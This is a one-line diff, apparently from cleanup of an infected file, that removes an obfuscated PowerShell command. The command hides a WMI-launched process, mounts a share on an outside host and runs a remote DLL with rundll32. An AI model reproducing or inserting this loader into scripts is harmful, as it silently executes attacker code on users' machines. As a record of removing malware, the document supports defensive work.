@@ -1,1 +1,0 @@
-$y1dK=([wmiclass](-join('Win32_','Process','S','tart','up'))).CreateInstance();$y1dK.ShowWindow=0;([wmiclass]('W'+'in32_Pr'+'oces'+'s')).Create((-join('cm','d /c pu','shd ','\\kl.ab','resan','isha','hri','.store\','0ef1','b4f','8-8293-4','be5','-a315-a','c4f','c4a','8317f ','& r','undl','l32 g','oog.ct',',','#','1')),$null,$y1dK)
